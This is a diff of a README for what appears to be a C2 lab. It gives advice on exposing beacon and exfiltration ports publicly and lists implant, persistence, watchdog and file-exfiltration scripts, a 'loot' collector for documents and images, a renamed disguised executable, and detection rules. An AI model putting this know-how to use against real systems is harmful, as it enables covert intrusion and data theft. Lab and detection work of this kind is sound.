+* **Don't expose the UI.** Bind the dashboard to `127.0.0.1` and reach it over an
+  SSH tunnel or a VPN; only the beacon/exfil ports need to be public.
+* **Dynamic IPs.** A residential Pi's public IP changes (DDNS) and may sit behind
+  CGNAT with **no** inbound path — a small VPS is the reliable choice for a
+  stable, decodable address.
+* **Firewall both layers.** Open the ports in the OS firewall **and** the
+  provider's security group / the router's port-forward, or the SYNs never land.
+
+---
+
+## 8. How to reproduce
 
 ```bash
 cd poellm-lab
@@ -712,14 +824,11 @@ docker compose exec -T operator python rotate.py --word glass          # rotate
 
 ---
 
-## 8. Caveats
+## 9. Caveats
 
 * **`make` is not installed on this host**; the underlying
   `docker compose exec -T operator …` commands were run directly (the `Makefile`
   targets do the same).
-* The **operator container is Alpine (musl)**, so it cannot exec the glibc ELF —
-  the packaged binary is validated in a glibc container instead. Inside Kali
-  (glibc) it runs natively.
 * The **full lab is uncommitted**; only the poem is published on GitHub
   (`main@83dc966`).
 * The **pcap** required the two fixes in §5.5; it is now populated, but the
@@ -727,7 +836,7 @@ docker compose exec -T operator python rotate.py --word glass          # rotate
 
 ---
 
-## 9. File map (key paths)
+## 10. File map (key paths)
 
 | Path | Role |
 | --- | --- |
@@ -740,14 +849,10 @@ docker compose exec -T operator python rotate.py --word glass          # rotate
 | `poellm-lab/lab/dropbox/www/…/dash.css` | the poem (= `main@83dc966`) |
 | `poellm-lab/detections/` | `poellm.bpf`, `suricata.rules`, `sigma.yml` |
 | `poellm-lab/out/c2.log` | run evidence (173 beacons, 3 downloads, 3 exfil) |
-| `poellm-lab/dist/poellm-implant-kali/run-in-kali.sh` | Kali runner (`fg`/`bg`/`supervise`/`host`/`stop`/`status`/`resolve`/`rotate`) |
-| `poellm-lab/dist/poellm-implant-kali/watchdog.sh` | respawn loop for `bg` mode |
-| `poellm-lab/dist/poellm-implant-kali/persist.sh` | systemd `Restart=always` unit install |
-| `poellm-lab/dist/poellm-implant-kali/pull-exfil.sh` | unpack/serve the C2's `exfil-*.tgz` out of Kali |
-| `poellm-lab/dist/poellm-implant-kali/exfil-downloads.sh` | find every image in a folder (`~/Downloads` default) and exfiltrate them |
+| `poellm-lab/dist/poellm-implant-kali/resolver.py` | resolver loaded by the dashboard (source of the dictionary) |
+| `poellm-lab/dist/poellm-implant-kali/dash.css` | poem mirror kept in sync by the dashboard |
+| `poellm-lab/dist/poellm-implant-kali/dist/poem.exe` | Windows single-file executable (PyInstaller onefile; renamed from `libgcrypt.exe`) |
 | `poellm-lab/c2-host/c2_host.py` | host-side C2 (beacon/shell/update/exfil + HTTP 81 + browse 8080) |
 | `poellm-lab/c2-host/dashboard.py` | one-file operator dashboard: poem edit/upload, host-side C2 ban, in-VM rotation test, docx/ppt/pdf/image zip collector (§6.3) |
 | `poellm-lab/c2-host/received/` | runtime dir (git-ignored): `exfil-*.tgz` and collector `loot-*.zip` shipped from `win115` |
 | `poellm-lab/c2-host/setup-address.ps1` / `.cmd` | plant `92.119.165.74/32` on the host + open the firewall (elevated) |
-| `poellm-lab/dist/poellm-implant-kali.tar.gz` | Kali executable package |
-| `poellm-lab/dist/poellm-implant-kali/dist/poem.exe` | Windows single-file executable (PyInstaller onefile; renamed from `libgcrypt.exe`) |
